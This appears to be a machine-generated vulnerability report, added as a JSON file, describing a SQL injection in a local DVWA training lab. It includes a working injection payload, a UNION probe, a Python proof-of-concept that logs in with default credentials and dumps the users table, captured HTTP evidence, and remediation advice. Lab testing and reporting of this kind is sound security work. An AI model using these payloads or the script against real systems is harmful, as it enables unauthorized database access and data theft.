@@ -1,0 +1,44 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page (id parameter)",
+    "severity": "medium",
+    "timestamp": "2026-12-11 09:18:04 UTC",
+    "description": "The `id` GET parameter of the SQL Injection page (`/vulnerabilities/sqli/`) at `http://host.docker.internal:4280` is concatenated directly into a SQL query without sanitization (DVWA security level Low), allowing an authenticated user to break out of the string literal and alter the query, returning all rows of the `users` table.",
+    "impact": "An authenticated DVWA user can read arbitrary records from the back-end MySQL database via the vulnerable query, demonstrated by dumping all 5 rows of the `users` table (user IDs, first names, last names). In a real deployment this class of flaw allows full database data exfiltration (credentials, PII) and potential further pivoting (e.g. UNION-based extraction, file read via LOAD_FILE).",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At DVWA security level Low, the SQL Injection module builds its query by concatenating the raw `id` GET parameter into a `SELECT ... WHERE user_id = '$id'` statement with no escaping, parameterization, or type checking. Submitting `id=1' OR '1'='1'#` closes the string literal, injects an always-true OR condition, and comments out the trailing quote, changing the query to return every row of the `users` table instead of one. The response renders each returned row in the page's \"ID / First name / Surname\" output, confirming data exfiltration. The baseline request `id=1` returns exactly 1 row (the admin user), while the injected payload returns 5 rows (all users), proving the injected SQL predicate changed the result set.",
+    "poc_description": "1. Log in to DVWA at `http://host.docker.internal:4280/login.php` with `admin` / `password` (POST includes CSRF `user_token` from the login page; a fresh `PHPSESSID` is issued).\n2. Set DVWA security level to Low (POST to `/security.php` with `security=low&seclev_submit=Submit&user_token=<token>`; the lab was found at level `impossible` and was switched to `low` as required by the engagement).\n3. Send the baseline request `GET /vulnerabilities/sqli/?id=1&Submit=Submit` with the session cookie — it returns exactly 1 row (ID: 1, First name: admin, Surname: admin).\n4. Submit the payload `1' OR '1'='1'#` in the `id` parameter: `GET /vulnerabilities/sqli/?id=1%27+OR+%271%27%3D%271%27%23&Submit=Submit`.\n5. Observe the response returns 5 rows — the entire `users` table — instead of one, confirming the injected SQL predicate was executed.",
+    "poc_script_code": "```python\nimport re, requests\n\nBASE = \"http://host.docker.internal:4280\"\n\ndef token(html):\n    m = re.search(r\"name=['\\\"]user_token['\\\"]\\s+value=['\\\"]([0-9a-f]{16,64})['\\\"]\", html)\n    return m.group(1) if m else None\n\ns = requests.Session()\n\n# 1. Log in\ns.get(BASE + \"/login.php\")\ns.post(BASE + \"/login.php\", data={\n    \"username\": \"admin\", \"password\": \"password\",\n    \"Login\": \"Login\", \"user_token\": token(s.get(BASE + \"/login.php\").text)})\n\n# 2. Security level -> low\nt = token(s.get(BASE + \"/security.php\").text)\ns.post(BASE + \"/security.php\", data={\n    \"security\": \"low\", \"seclev_submit\": \"Submit\", \"user_token\": t})\n\n# 3. Baseline: one row\nr0 = s.get(BASE + \"/vulnerabilities/sqli/\", params={\"id\": \"1\", \"Submit\": \"Submit\"})\nprint(re.findall(r\"<pre>(.*?)</pre>\", r0.text, re.S))  # 1 row: admin\n\n# 4. Payload: dumps all users\npayload = \"1' OR '1'='1'#\"\nr1 = s.get(BASE + \"/vulnerabilities/sqli/\", params={\"id\": payload, \"Submit\": \"Submit\"})\nprint(r1.url)\nprint(re.findall(r\"<pre>(.*?)</pre>\", r1.text, re.S))  # 5 rows: all users\n```",
+    "remediation_steps": "Use parameterized queries (prepared statements) instead of string concatenation for the `id` parameter — DVWA's own `impossible` level implementation for this module is the reference fix. Additionally cast `id` to an integer server-side and validate it before use, and run the application at the highest available DVWA security level.",
+    "evidence": "Exact payload submitted to the vulnerable `id` parameter (URL-encoded as sent):\n\n```http\nGET /vulnerabilities/sqli/?id=1%27+OR+%271%27%3D%271%27%23&Submit=Submit HTTP/1.1\nHost: host.docker.internal:4280\n```\n\nDecoded payload: `1' OR '1'='1'#`\n\nBaseline response (`id=1`) returned 1 row:\n\n```html\n<pre>ID: 1 | First name: admin | Surname: admin</pre>\n```\n\nRaw HTTP response with the payload (status `200 OK`, `Server: nginx/1.30.6`, `X-Powered-By: PHP/8.5.11`) — 5 rows returned from the `users` table, confirming the injected always-true predicate dumped the whole table:\n\n```html\n<pre>ID: 1' OR '1'='1'# | First name: admin | Surname: admin</pre>\n<pre>ID: 1' OR '1'='1'# | First name: Gordon | Surname: Brown</pre>\n<pre>ID: 1' OR '1'='1'# | First name: Hack | Surname: Me</pre>\n<pre>ID: 1' OR '1'='1'# | First name: Pablo | Surname: Picasso</pre>\n<pre>ID: 1' OR '1'='1'# | First name: Bob | Surname: Smith</pre>\n```\n\nResult-set differential: baseline = 1 row, payload = 5 rows (entire table). Proxy exchange IDs captured via Caido: payload request `21`, baseline control request `20` (a second UNION-based probe `1' UNION SELECT user, password FROM users #` was captured as request `22` but returned an empty result set, indicating that column set is not present in this table's current schema; the OR-based dump above is the confirmed proof).",
+    "assumptions": "Requires an authenticated DVWA session (credentials `admin` / `password` provided by the lab owner) and DVWA security level set to Low, per the engagement instructions. The target is an authorized local lab owned by the requester.",
+    "counterevidence": "Checked for controls that could neutralize the finding: at security level Low the module applies no escaping, parameterization, type-casting, or WAF-style filtering to `id` — the payload was accepted verbatim and reflected in the response output. The lab was initially at security level `impossible` (where DVWA uses prepared statements and would have blocked this), but the engagement explicitly specifies level Low, which was set via the lab's own `/security.php` control before testing; the vulnerability is confirmed at the required configuration. Authentication is required to reach the module, which limits exposure but does not remove the flaw. A UNION-based attempt to select `user, password` columns returned no rows (those columns are not in this table's schema), so the demonstrated impact is bounded to the columns actually stored in the `users` table.",
+    "confidence": "high",
+    "confidence_rationale": "Working PoC executed against the live target: the payload request returned all 5 rows of the users table versus 1 row for the baseline, with both exchanges captured in the proxy.",
+    "severity_change_conditions": "Confirmation that the database user has rights beyond SELECT (e.g. file read/write or administrative privileges) would raise severity to critical; restricting the module to security level impossible (prepared statements) would eliminate the vulnerability.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "21",
+      "20",
+      "22"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "ed7cc43e",
+    "agent_name": "Root Agent"
+  }
+]
